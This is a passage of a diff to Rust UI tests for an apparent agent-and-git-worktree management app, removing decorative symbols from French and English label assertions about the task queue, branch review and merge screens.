-    assert!(h.query_by_label("⚠ Elle attend des tâches non terminées : #k3f Invoice PDF (À faire). La démarrer quand même ?").is_some());
+    assert!(h.query_by_label("Elle attend des tâches non terminées : #k3f Invoice PDF (À faire). La démarrer quand même ?").is_some());
     assert_eq!(sent_creations(&h).len(), 1, "not started before the answer");
     h.get_by_label("Démarrer la tâche").click();
     steps(&mut h, 3);
@@ -5123,7 +5199,7 @@ fn the_queue_lists_what_needs_the_user_in_order_and_a_card_row_goes_to_its_space
     let dir = temp_dir("queue-list");
     let mut h = harness(&dir);
     let (_, blog, _, writer) = queue_scene(&mut h);
-    assert!(h.query_by_label("◆ À vous (2)").is_some(), "the waiting card and the review; the ready tasks are listed, not counted");
+    assert!(h.query_by_label("À vous (2)").is_some(), "the waiting card and the review; the ready tasks are listed, not counted");
     let watched: Vec<String> = h
         .state()
         .agent_sent()
@@ -5152,7 +5228,7 @@ fn the_queue_lists_what_needs_the_user_in_order_and_a_card_row_goes_to_its_space
     assert!(!app.queue_open());
     assert_eq!((app.world.space.as_deref(), app.world.focused.as_deref()), (Some(blog.as_str()), Some(writer.as_str())));
     assert!(!app.world.card(&writer).unwrap().attention, "looked at: its alert is acknowledged");
-    assert!(h.query_by_label("◆ À vous (2)").is_some(), "the question stays until it is answered");
+    assert!(h.query_by_label("À vous (2)").is_some(), "the question stays until it is answered");
 }
 
 #[test]
@@ -5162,7 +5238,7 @@ fn a_task_row_shows_the_task_in_its_panel_and_offers_its_card() {
     let (shop, blog, front, _) = queue_scene(&mut h);
     h.state_mut().dispatch(vec![Event::EnterSpace(blog), Event::FocusCard(front.clone())]);
     steps(&mut h, 2);
-    h.get_by_label("◆ À vous (2)").click();
+    h.get_by_label("À vous (2)").click();
     steps(&mut h, 2);
     queue_item(&h, "#q7m Rate limit").click();
     steps(&mut h, 3);
@@ -5230,7 +5306,7 @@ fn a_row_leaves_as_soon_as_its_cause_does() {
     assert!(!h.state().queue_open());
     h.state_mut().dispatch(vec![Event::FocusCard(writer)]);
     steps(&mut h, 2);
-    assert!(h.query_by_label("◆ À vous (0)").is_some(), "only ready tasks are left: listed, not counted");
+    assert!(h.query_by_label("À vous (0)").is_some(), "only ready tasks are left: listed, not counted");
 }
 
 #[test]
@@ -5238,7 +5314,7 @@ fn an_empty_queue_says_so() {
     let dir = temp_dir("queue-empty");
     let mut h = harness(&dir);
     steps(&mut h, 2);
-    h.get_by_label("◆ À vous (0)").click();
+    h.get_by_label("À vous (0)").click();
     steps(&mut h, 2);
     assert!(h.query_by_label("Rien ne vous attend pour l'instant.").is_some());
     h.key_press(Key::Escape);
@@ -5270,9 +5346,9 @@ fn the_next_shortcut_and_the_palette_start_with_the_queue() {
     steps(&mut h, 2);
     assert!(h.state().jump_open());
     let y = |h: &Harness<'_, App>, text: &str| h.get_by_label_contains(text).rect().center().y;
-    assert!(y(&h, "● writer") < y(&h, "✔ #q7m Rate limit  ·  shop"));
-    assert!(y(&h, "✔ #q7m Rate limit") < y(&h, "■ shop"));
-    assert!(h.query_by_label_contains("✔ #k3f").is_none(), "ready tasks wait for the queue list");
+    assert!(y(&h, "writer") < y(&h, "#q7m Rate limit  ·  shop"));
+    assert!(y(&h, "#q7m Rate limit") < y(&h, "shop  —  1 terminal"));
+    assert!(h.query_by_label_contains("Invoice PDF  ·  shop").is_none(), "ready tasks wait for the queue list");
     h.key_press(Key::ArrowDown);
     steps(&mut h, 1);
     h.key_press(Key::Enter);
@@ -5305,7 +5381,7 @@ fn the_queue_in_english() {
     let dir = temp_dir("queue-english");
     let mut h = harness_in(&dir, Lang::En);
     queue_scene(&mut h);
-    assert!(h.query_by_label("◆ Your turn (2)").is_some());
+    assert!(h.query_by_label("Your turn (2)").is_some());
     ctrl_shift(&h, Key::Q);
     steps(&mut h, 2);
     for label in ["Your turn (2)", "Waiting for your answer (1)", "To review (1)", "Ready to start (2)", "Go to card", "↑↓ choose · Enter go · Esc close"] {
@@ -5335,10 +5411,10 @@ fn the_top_bar_keeps_the_queue_button_in_view_on_a_narrow_window() {
     let reviews = (0..120).map(|n| agent_task(&format!("t{n}"), &format!("r{n}"), &format!("Review {n}"), protocol::TaskStatus::Review)).collect();
     h.state_mut().dispatch(vec![task_board("p-group-0", reviews)]);
     steps(&mut h, 4);
-    let button = h.get_by_label("◆ À vous (120)").rect();
+    let button = h.get_by_label("À vous (120)").rect();
     assert!(button.max.x <= 640.0 && button.min.x >= 0.0, "in the window: {button:?}");
-    // The chips that do not fit scroll under their "▾ N" menu, which keeps left of the button.
-    let menu = h.get_by_label_contains("▾ ").rect();
+    // The chips that do not fit scroll under their menu, which keeps left of the button.
+    let menu = h.get_by_label_contains("autres projets").rect();
     assert!(menu.max.x <= button.min.x, "{menu:?} {button:?}");
 }
 
@@ -5551,10 +5627,10 @@ fn a_worktree_from_the_strip_is_reviewed_whole_or_commit_by_commit() {
     assert!(h.state().world.changes_open, "the panel opens");
     assert_eq!(last_review(&h), (last_review(&h).0, INVOICES.to_string(), None));
     assert!(h.query_by_label("Chargement de la revue…").is_some());
-    assert!(h.query_by_label("📁 worktree invoices").is_some(), "the reviewed worktree, not the group's folder");
+    assert!(h.query_by_label("worktree invoices").is_some(), "the reviewed worktree, not the group's folder");
 
     answer_review(&mut h, "p-shop", Some(review_summary(protocol::ReviewState::Ahead)), None);
-    for label in ["par rapport à main ▾", "↑2 ↓1", "⚠ main a avancé d'un commit depuis le départ de cette branche", "Tous les commits (2)", "3 fichiers modifiés", "+14", "−3"] {
+    for label in ["par rapport à main", "↑2 ↓1", "main a avancé d'un commit depuis le départ de cette branche", "Tous les commits (2)", "3 fichiers modifiés", "+14", "−3"] {
         assert!(h.query_by_label(label).is_some(), "{label} missing");
     }
     for file in ["src/pdf.rs", "docs/new name.md", "assets/logo.png"] {
@@ -5610,19 +5686,19 @@ fn a_worktree_from_the_strip_is_reviewed_whole_or_commit_by_commit() {
     assert!(h.query_by_label("3 fichiers modifiés").is_some());
 
     // Another base.
-    h.get_by_label("par rapport à main ▾").click();
+    h.get_by_label("par rapport à main").click();
     steps(&mut h, 2);
     assert!(h.query_by_label("main (par défaut)").is_some());
     h.get_by_label("develop").click();
     steps(&mut h, 3);
     assert_eq!(last_review(&h).2.as_deref(), Some("develop"));
     answer_review(&mut h, "p-shop", None, Some(protocol::Problem::ReviewBaseNotFound { base: "develop".into() }));
-    assert!(h.query_by_label("⚠ base introuvable : develop").is_some());
+    assert!(h.query_by_label("base introuvable : develop").is_some());
 
     // Back to the group's working changes, then to the review again (asked afresh).
     h.get_by_label("Changements en cours").click();
     steps(&mut h, 3);
-    assert!(h.query_by_label("Suivre").is_some() && h.query_by_label("📁 worktree invoices").is_none());
+    assert!(h.query_by_label("Suivre").is_some() && h.query_by_label("worktree invoices").is_none());
     let asked = review_cmds(&h).len();
     h.get_by_label("Revue de branche").click();
     steps(&mut h, 3);
@@ -5657,7 +5733,7 @@ fn the_mode_switch_reviews_the_group_folder_and_says_when_there_is_nothing_to_re
     h.get_by_label("Revue de branche").click();
     steps(&mut h, 3);
     assert_eq!(last_review(&h).1, "/home/me/api");
-    assert!(h.query_by_label("📁 /home/me/api").is_some(), "the group's own folder");
+    assert!(h.query_by_label("/home/me/api").is_some(), "the group's own folder");
     let mut s = review_summary(protocol::ReviewState::UpToDate);
     s.branch = Some("feat".into());
     s.uncommitted = protocol::ReviewFiles {
@@ -5687,12 +5763,12 @@ fn the_mode_switch_reviews_the_group_folder_and_says_when_there_is_nothing_to_re
     assert!(h.query_by_label("Aucun historique commun avec main : choisissez une autre base.").is_some());
     // A problem from the agent, translated.
     h.state_mut().dispatch(vec![folder_changes(&id, "/home/me/api", "feat")]);
-    h.get_by_label("par rapport à main ▾").click();
+    h.get_by_label("par rapport à main").click();
     steps(&mut h, 2);
     h.get_by_label("develop").click();
     steps(&mut h, 3);
     answer_review(&mut h, &id, None, Some(protocol::Problem::ReviewNoCommits));
-    assert!(h.query_by_label("⚠ Cette branche n'a encore aucun commit.").is_some());
+    assert!(h.query_by_label("Cette branche n'a encore aucun commit.").is_some());
 }
 
 #[test]
@@ -5726,7 +5802,7 @@ fn a_task_in_review_opens_its_review_from_the_tasks_panel_and_the_queue() {
     assert!(h.state().world.changes_open && review_cmds(&h).len() > asked);
     assert_eq!(last_review(&h).1, INVOICES);
     assert_eq!(h.state().world.space.as_deref(), Some(shop.as_str()), "the task's group opens");
-    assert!(h.query_by_label("📁 worktree invoices").is_some(), "the panel shows the task's group");
+    assert!(h.query_by_label("worktree invoices").is_some(), "the panel shows the task's group");
 }
 
 #[test]
@@ -5768,9 +5844,9 @@ fn the_review_in_english() {
     for label in [
         "Working changes",
         "Review branch",
-        "📁 worktree invoices",
-        "against main ▾",
-        "⚠ main moved ahead by 1 commit since this branch started",
+        "worktree invoices",
+        "against main",
+        "main moved ahead by 1 commit since this branch started",
         "All commits (2)",
         "3 files changed",
         "Modified file src/pdf.rs",
@@ -5819,7 +5895,7 @@ fn an_older_agent_disables_review_and_merges_tags_and_crossed_histories_are_said
         "Commit [fusion] fix: rounding",
         "Commit feat: totals with taxes",
         "(pas une branche : une étiquette ou un commit)",
-        "⚠ Cette branche et main se sont fusionnées l'une l'autre : les fichiers peuvent inclure des changements que main a déjà.",
+        "Cette branche et main se sont fusionnées l'une l'autre : les fichiers peuvent inclure des changements que main a déjà.",
     ] {
         assert!(h.query_by_label(label).is_some(), "{label} missing");
     }
@@ -5887,7 +5963,7 @@ fn a_branch_is_merged_from_its_review_then_cleaned_up_and_its_task_done() {
         "Avance rapide si possible",
         "Squash en un seul commit",
         "Rebase, puis avance rapide",
-        "⚠ main a avancé d'un commit depuis le début de la branche : le résultat réunit ce travail plus récent et la branche.",
+        "main a avancé d'un commit depuis le début de la branche : le résultat réunit ce travail plus récent et la branche.",
         "Les hooks git s'exécutent comme d'habitude : dans la copie privée pendant la préparation (post-checkout, pre-merge-commit, commit-msg…), puis post-merge dans le worktree de main à la fin.",
         "En cas de conflit, rien n'est appliqué et les fichiers en conflit sont listés.",
         "Rien n'est poussé.",
@@ -5919,7 +5995,7 @@ fn a_branch_is_merged_from_its_review_then_cleaned_up_and_its_task_done() {
     answer_merge(&mut h, protocol::MergeOutcome::StillRunning { secs: 60 });
     assert!(h.query_by_label("git travaille encore après 60 s, à part : le résultat s'affiche ici quand il a fini.").is_some());
     answer_merge(&mut h, protocol::MergeOutcome::Merged { base_head: "c".repeat(40), branch_head: "2".repeat(40), fast_forward: false });
-    assert!(h.query_by_label("✔ feat/invoices fusionnée dans main (maintenant à ccccccc).").is_some());
+    assert!(h.query_by_label("feat/invoices fusionnée dans main (maintenant à ccccccc).").is_some());
     assert!(h.query_by_label("Supprimer le worktree…").is_some());
     h.get_by_label("Passer la tâche q7m à terminée").click();
     steps(&mut h, 3);
@@ -5928,7 +6004,7 @@ fn a_branch_is_merged_from_its_review_then_cleaned_up_and_its_task_done() {
     task.status = protocol::TaskStatus::Done;
     h.state_mut().dispatch(vec![task_board("p-shop", vec![task])]);
     steps(&mut h, 3);
-    assert!(h.query_by_label("✔ La tâche q7m est terminée.").is_some());
+    assert!(h.query_by_label("La tâche q7m est terminée.").is_some());
     // The cleanup window, with its own rule: this worktree has a terminal and changes, it is kept.
     h.get_by_label("Supprimer le worktree et la branche feat/invoices…").click();
     steps(&mut h, 3);
@@ -5978,7 +6054,7 @@ fn a_conflict_is_reported_with_a_terminal_to_resolve_it_and_failures_are_said() 
     }
     answer_merge(&mut h, MergeOutcome::Conflicted { files: vec!["src/pdf.rs".into(), "docs/new name.md".into()], more: 3 });
     for label in [
-        "⚠ Conflit pendant la préparation du résultat à part : rien n'a été appliqué, vos worktrees n'ont pas été touchés. Fichiers en conflit :",
+        "Conflit pendant la préparation du résultat à part : rien n'a été appliqué, vos worktrees n'ont pas été touchés. Fichiers en conflit :",
         "  • src/pdf.rs",
         "  • docs/new name.md",
         "… et 3 de plus",
@@ -6013,7 +6089,7 @@ fn a_conflict_is_reported_with_a_terminal_to_resolve_it_and_failures_are_said() 
         (
             MergeOutcome::PartlyWritten { base: "main".into(), base_head: "b".repeat(40), result: "c".repeat(40), detail: "cannot lock ref".into() },
             vec![
-                "⚠ L'avance rapide a échoué à mi-chemin (cannot lock ref) : dans le worktree de main, l'index et les fichiers sont au résultat ccccccc, mais la branche main est encore à bbbbbbb. Rien d'autre n'a été fait. Choisissez l'une des deux commandes, dans ce worktree :",
+                "L'avance rapide a échoué à mi-chemin (cannot lock ref) : dans le worktree de main, l'index et les fichiers sont au résultat ccccccc, mais la branche main est encore à bbbbbbb. Rien d'autre n'a été fait. Choisissez l'une des deux commandes, dans ce worktree :",
                 "Pour terminer : git update-ref refs/heads/main cccccccccccccccccccccccccccccccccccccccc bbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbb",
                 "Pour revenir en arrière : git read-tree -m -u cccccccccccccccccccccccccccccccccccccccc bbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbb",
             ],
@@ -6125,6 +6201,7 @@ fn merging_in_english() {
     let mut h = harness_in(&dir, Lang::En);
     merge_review(&mut h, review_summary(protocol::ReviewState::Ahead));
     assert!(click_merge(&mut h, "Merge…"));
+    steps(&mut h, 30);
     h.get_by_label("Rebase, then fast-forward").click();
     steps(&mut h, 4);
     for label in [
@@ -6143,7 +6220,7 @@ fn merging_in_english() {
     confirm_merge(&mut h, "Merge");
     assert!(matches!(merges_sent(&h).last(), Some(protocol::AgentCmd::Merge { strategy: protocol::MergeStrategy::Rebase, .. })));
     answer_merge(&mut h, protocol::MergeOutcome::Conflicted { files: vec!["src/pdf.rs".into()], more: 0 });
-    for label in ["⚠ Conflict while preparing the result aside: nothing was applied, your worktrees were not touched. Conflicting files:", "Open a terminal in the branch's worktree"] {
+    for label in ["Conflict while preparing the result aside: nothing was applied, your worktrees were not touched. Conflicting files:", "Open a terminal in the branch's worktree"] {
         assert!(h.query_by_label(label).is_some(), "{label} missing");
     }
     h.get_by_label("Close").click();
@@ -6154,7 +6231,7 @@ fn merging_in_english() {
     // A rebase leaves the branch's own commits: no cleanup button, the honest wording instead.
     assert!(h.query_by_label("Remove the worktree…").is_none());
     let said = format!(
-        "⚠ feat/invoices has commits made after this merge: they are in no other branch. Merge them first; git branch -D feat/invoices would discard them. The cleanup keeps this worktree ({INVOICES}) and the branch meanwhile."
+        "feat/invoices has commits made after this merge: they are in no other branch. Merge them first; git branch -D feat/invoices would discard them. The cleanup keeps this worktree ({INVOICES}) and the branch meanwhile."
     );
     assert!(h.query_by_label(&said).is_some(), "the worktree list shows another head than the one merged");
 }
